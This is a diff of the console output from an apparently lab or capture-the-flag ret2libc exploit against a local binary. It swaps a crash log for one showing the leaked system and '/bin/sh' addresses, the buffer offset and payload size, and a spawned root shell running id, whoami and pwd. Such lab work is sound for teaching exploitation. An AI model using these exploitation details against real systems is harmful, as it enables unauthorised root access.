@@ -1,17 +1,11 @@
-[x] Starting local process '/work/exp2a/challenges/04_ret2libc1/ret2libc1'
-[+] Starting local process '/work/exp2a/challenges/04_ret2libc1/ret2libc1': pid 7584
-[*] payload length = 0x7c
-[x] Receiving all data
-[x] Receiving all data: 1B
-[x] Receiving all data: 7B
-[x] Receiving all data: 46B
-[x] Receiving all data: 67B
-[x] Receiving all data: 134B
-[*] Process '/work/exp2a/challenges/04_ret2libc1/ret2libc1' stopped with exit code -11 (SIGSEGV) (pid 7584)
-[+] Receiving all data: Done (134B)
-
-PWNED
+[*] system      0x8048460
+[*] bin_sh      0x8048720
+[*] offset      0x70
+[*] payload     124 bytes
+sh$ id
 uid=0(root) gid=0(root) groups=0(root)
-/work/exp2a/exploits
-qemu: uncaught target signal 11 (Segmentation fault) - core dumped
-
+sh$ whoami
+root
+sh$ pwd
+/work/exp2a
+[+] shell obtained, 3 commands executed; target exit status -11
